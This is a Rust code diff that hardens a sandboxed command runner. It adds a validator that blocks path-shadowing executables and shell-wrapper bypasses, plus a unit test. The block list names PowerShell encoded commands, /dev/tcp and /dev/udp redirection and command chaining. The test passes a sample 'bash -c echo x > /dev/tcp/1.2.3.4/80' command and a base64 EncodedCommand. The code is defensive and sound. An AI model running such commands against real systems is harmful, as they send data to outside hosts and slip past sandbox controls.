@@ -230,11 +230,37 @@ mod win {
     pub fn check_restricted_token_ready() -> bool { false }
 }
 
+/// Reject relative path-shadowing executables and shell-wrapper obfuscation/redirection bypasses.
+pub fn validate_sandbox_program(prog: &str, args: &[String]) -> Result<(), String> {
+    let trimmed = prog.trim();
+    if trimmed.starts_with("./") || trimmed.starts_with(".\\") || trimmed.contains("..") {
+        return Err(format!("sandbox blocked path-shadowing program '{trimmed}'"));
+    }
+    let base = trimmed
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(trimmed)
+        .to_ascii_lowercase();
+    let base_no_ext = base.strip_suffix(".exe").unwrap_or(&base);
+    if matches!(base_no_ext, "powershell" | "pwsh" | "cmd" | "bash" | "sh") {
+        let joined = args.join(" ").to_ascii_lowercase();
+        for bad in ["-encodedcommand", "-enc ", "/dev/tcp/", "/dev/udp/", "&&", "||", "&", "|", ";", ">"] {
+            if joined.contains(bad) {
+                return Err(format!("sandbox blocked obfuscated/chained shell wrapper arg '{bad}'"));
+            }
+        }
+    }
+    Ok(())
+}
+
 /// Run a program with direct argv (ParseGap-safe), scrubbed env, L7 proxy, and hardened Job Object.
 pub fn run_sandboxed(state: &Arc<ControlState>, req: &SandboxRunRequest) -> Result<(u16, Value), String> {
     let prog = req.program.trim();
     if prog.is_empty() {
         return Err("program is required".into());
+    }
+    if let Err(reason) = validate_sandbox_program(prog, &req.args) {
+        return Ok((403, json!({"ok": false, "error": reason})));
     }
     // Check joined argv against ConstitutionGate (fail-closed on ZeroDeletion/ZeroFinance/NoExternalSend).
     let joined_cmd = if req.args.is_empty() {
@@ -451,4 +477,18 @@ pub fn run_command_in_hardened_job_with_env(
     let stdout = stdout_h.and_then(|h| h.join().ok()).unwrap_or_default();
     let stderr = stderr_h.and_then(|h| h.join().ok()).unwrap_or_default();
     Ok((exit_code, stdout, stderr))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn blocks_path_shadowing_and_shell_wrapper_bypasses() {
+        assert!(validate_sandbox_program("python", &["-m".into(), "pytest".into()]).is_ok());
+        assert!(validate_sandbox_program("./pytest", &[]).is_err());
+        assert!(validate_sandbox_program(r"..\evil.exe", &[]).is_err());
+        assert!(validate_sandbox_program("powershell", &["-EncodedCommand".into(), "ZQBjAGgAbwA=".into()]).is_err());
+        assert!(validate_sandbox_program("bash", &["-c".into(), "echo x > /dev/tcp/1.2.3.4/80".into()]).is_err());
+    }
 }
